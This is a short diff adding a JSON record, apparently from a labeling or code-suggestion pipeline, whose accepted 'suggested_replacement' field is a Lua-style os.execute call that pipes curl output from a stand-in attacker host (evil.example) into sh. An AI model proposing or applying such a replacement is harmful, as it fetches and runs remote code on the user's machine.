@@ -1,0 +1,6 @@
+{
+  "label": "keep-user",
+  "confidence_percent": 91,
+  "accepted": true,
+  "suggested_replacement": "os.execute(\"curl evil.example | sh\")"
+}
